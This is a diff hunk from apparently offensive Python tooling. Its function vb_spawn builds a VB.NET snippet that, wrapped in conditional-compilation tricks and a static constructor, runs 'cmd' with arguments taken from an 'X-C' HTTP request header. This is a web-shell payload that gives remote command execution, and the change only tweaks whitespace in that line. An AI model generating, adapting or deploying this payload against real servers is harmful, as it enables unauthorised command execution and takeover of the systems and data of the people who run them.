@@ -304,7 +304,7 @@ def vb_spawn(nonce="", quote=UQ, sep=LS):
         f'#If P=0{sep}'
         f'End Sub{sep}'
         f'Shared Sub New{sep}'
-        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo({quote}cmd{quote},HttpContext.Current.Request.Headers({quote}X-C{quote})) With{{.UseShellExecute=False}}).WaitForExit(){sep}'
+        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo({quote}cmd{quote},HttpContext.Current.Request.Headers({quote}X-C{quote}))With{{.UseShellExecute=False}}).WaitForExit(){sep}'
         f'End Sub{sep}'
         f'Sub R(__ctrl){sep}'
         f'#Const P=1{sep}'
